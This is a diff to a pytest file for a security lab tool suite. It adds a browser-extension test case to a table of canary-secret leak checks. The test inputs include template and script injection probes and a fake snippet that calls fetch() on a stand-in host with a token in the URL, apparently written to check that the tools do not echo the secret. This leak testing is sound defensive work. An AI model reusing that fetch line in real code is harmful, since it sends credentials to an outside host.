@@ -8,12 +8,13 @@ import sys
 import pytest
 from test_pcap_auto import client, send  # noqa: F401
 
-from lab import case_study2, case_study4, cloud_log, command_tool, dns_tool, header_tool, log_check, login_log, perm_tool, port_tool, securitytxt_tool, startup_tool
+from lab import case_study2, case_study4, cloud_log, command_tool, dns_tool, extension_tool, header_tool, log_check, login_log, perm_tool, port_tool, securitytxt_tool, startup_tool
 
 SECRET = "Zq7CanaryX9k2Lm4"
 JUNK = ["\0", "\x1b[31m", "%", "%s", "{{7*7}}", "<script>", '"', "'", "\\", "[", "]", "(", ")", "::", "-1", "9" * 20, "\u2028", "٣", "²", "=", ";", "\r", "\t", " " * 50]
 CASES = {
     "/tools/dns": ([s[1] for s in dns_tool.SAMPLES.values()], ""),
+    "/tools/extension": ([s[1] for s in extension_tool.SAMPLES.values()], f'\nconst api_key = "{SECRET}"; eval(x, token="{SECRET}"); fetch("https://a.example/?token={SECRET}")\n'),
     "/tools/headers": ([s[1] for s in header_tool.SAMPLES.values()], f"\nSet-Cookie: session={SECRET}; Path=/"),
     "/tools/securitytxt": ([securitytxt_tool.sample_text(k) for k in securitytxt_tool.SAMPLES], f"\nPolicy: https://a.example/?token={SECRET}\npassword: {SECRET}\n"),
     "/tools/ports": ([s[1] for s in port_tool.SAMPLES.values()], ""),
